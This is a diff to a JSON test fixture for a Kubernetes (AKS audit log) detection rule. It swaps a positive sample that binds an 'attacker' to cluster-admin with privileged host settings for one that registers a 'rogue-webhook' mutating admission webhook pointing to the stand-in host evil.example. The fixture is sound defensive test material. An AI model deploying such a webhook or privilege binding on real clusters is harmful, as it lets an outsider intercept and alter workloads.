@@ -3,9 +3,10 @@
   "table": "AKSAudit",
   "schema": "(RequestObject:dynamic, RequestUri:string, ResponseStatus:dynamic, SourceIps:dynamic, TimeGenerated:datetime, User:dynamic, Verb:string)",
   "positive_rows": [
-    "dynamic({\"metadata\":{\"name\":\"binding-01\"},\"roleRef\":{\"name\":\"cluster-admin\"},\"subjects\":[{\"name\":\"attacker\"}],\"spec\":{\"template\":{\"spec\":{\"hostPID\":true,\"hostNetwork\":true,\"containers\":[{\"securityContext\":{\"privileged\":true}}]}}}}), \"mutatingwebhookconfigurations\", dynamic({\"test\":true}), dynamic({\"test\":true}), datetime(2026-01-01T10:00:00Z), dynamic({\"test\":true}), \"create\""
+    "dynamic({\"metadata\":{\"name\":\"rogue-webhook\"},\"webhooks\":[{\"clientConfig\":{\"url\":\"https://evil.example/mutate\"}}]}), \"/apis/admissionregistration.k8s.io/v1/mutatingwebhookconfigurations\", dynamic({\"code\":201}), dynamic([\"198.51.100.77\"]), datetime(2026-01-01T10:00:00Z), dynamic({\"username\":\"compromised-admin@contoso.com\"}), \"create\""
   ],
   "negative_rows": [
-    "dynamic({\"metadata\":{\"name\":\"benign-binding\"},\"roleRef\":{\"name\":\"view\"},\"subjects\":[{\"name\":\"benign-user\"}]}), \"/api/v1/namespaces/default/pods\", dynamic({\"benign\":\"test\"}), dynamic({\"benign\":\"test\"}), datetime(2026-01-01T10:05:00Z), dynamic({\"benign\":\"test\"}), \"get\""
-  ]
+    "dynamic({\"metadata\":{\"name\":\"app-cm\"},\"data\":{\"mode\":\"readonly\"}}), \"/api/v1/namespaces/default/configmaps\", dynamic({\"code\":200}), dynamic([\"10.0.0.5\"]), datetime(2026-01-01T10:05:00Z), dynamic({\"username\":\"ci-deployer\"}), \"get\""
+  ],
+  "behavioral": true
 }
